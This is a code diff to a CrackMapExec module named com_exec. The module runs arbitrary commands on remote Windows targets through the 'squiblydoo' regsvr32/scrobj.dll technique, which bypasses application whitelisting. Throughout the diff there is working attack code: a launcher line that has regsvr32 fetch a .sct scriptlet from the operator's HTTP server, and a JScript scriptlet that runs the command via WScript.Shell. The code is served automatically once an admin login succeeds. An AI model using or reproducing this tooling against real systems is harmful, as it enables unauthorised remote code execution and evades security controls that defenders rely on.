@@ -5,7 +5,7 @@ import os
 class CMEModule:
 
     '''
-        Executes a command using a COM scriptlet to bypass whitelisting
+        Executes a command using a COM scriptlet to bypass whitelisting (a.k.a squiblydoo)
 
         Based on the awesome research by @subtee
 
@@ -13,53 +13,49 @@ class CMEModule:
         http://subt0x10.blogspot.com/2016/04/bypass-application-whitelisting-script.html
     '''
 
-    name='com_exec'
+    name='com_exec' #Really tempted just to call this squiblydoo
 
     description = 'Executes a command using a COM scriptlet to bypass whitelisting'
 
     required_server='http'
 
+    chain_support = True
+
     def options(self, context, module_options):
         '''
-            CMD      Command to execute on the target system(s) (Required if CMDFILE isn't specified)
+            COMMAND  Command to execute on the target system(s) (Required if CMDFILE isn't specified)
             CMDFILE  File contaning the command to execute on the target system(s) (Required if CMD isn't specified)
         '''
 
-        if not 'CMD' in module_options and not 'CMDFILE' in module_options:
-            context.log.error('CMD or CMDFILE options are required!')
-            sys.exit(1)
+        if not 'COMMAND' in module_options and not 'CMDFILE' in module_options:
+            context.log.error('COMMAND or CMDFILE options are required!')
+            exit(1)
 
-        if 'CMD' in module_options and 'CMDFILE' in module_options:
-            context.log.error('CMD and CMDFILE are mutually exclusive!')
-            sys.exit(1)
+        if 'COMMAND' in module_options and 'CMDFILE' in module_options:
+            context.log.error('COMMAND and CMDFILE are mutually exclusive!')
+            exit(1)
 
-        if 'CMD' in module_options:
-            self.command = module_options['CMD']
+        if 'COMMAND' in module_options:
+            self.command = module_options['COMMAND']
 
         elif 'CMDFILE' in module_options:
             path = os.path.expanduser(module_options['CMDFILE'])
 
             if not os.path.exists(path):
                 context.log.error('Path to CMDFILE invalid!')
-                sys.exit(1)
+                exit(1)
 
             with open(path, 'r') as cmdfile:
                 self.command = cmdfile.read().strip()
 
         self.sct_name = gen_random_string(5)
 
-    def on_admin_login(self, context, connection):
-
-        command = 'regsvr32.exe /u /n /s /i:http://{}/{}.sct scrobj.dll'.format(context.localip, self.sct_name)
-        connection.execute(command)
-        context.log.success('Executed command')
-
-    def on_request(self, context, request):
-        if '{}.sct'.format(self.sct_name) in request.path[1:]:
-            request.send_response(200)
-            request.end_headers()
-
-            com_script = '''<?XML version="1.0"?>
+    def launcher(self, context, command):
+        launcher = 'regsvr32.exe /u /n /s /i:http://{}/{}.sct scrobj.dll'.format(context.localip, self.sct_name)
+        return launcher
+    
+    def payload(self, context, command):
+        payload = '''<?XML version="1.0"?>
 <scriptlet>
 <registration
     description="Win32COMDebug"
@@ -69,16 +65,29 @@ class CMEModule:
 >
 <script language="JScript">
     <![CDATA[
-        var r = new ActiveXObject("WScript.Shell").Run("{}");
+        var r = new ActiveXObject("WScript.Shell").Run('{}');
     ]]>
 </script>
 </registration>
 <public>
     <method name="Exec"></method>
 </public>
-</scriptlet>'''.format(self.command)
+</scriptlet>'''.format(command)
 
-            request.wfile.write(com_script)
+        context.log.debug('Generated payload:\n' + payload)
+        
+        return payload
+
+    def on_admin_login(self, context, connection, launcher, payload):
+        connection.execute(launcher)
+        context.log.success('Executed squiblydoo')
+
+    def on_request(self, context, request, launcher, payload):
+        if '{}.sct'.format(self.sct_name) in request.path[1:]:
+            request.send_response(200)
+            request.end_headers()
+
+            request.wfile.write(payload)
             request.stop_tracking_host()
 
         else:
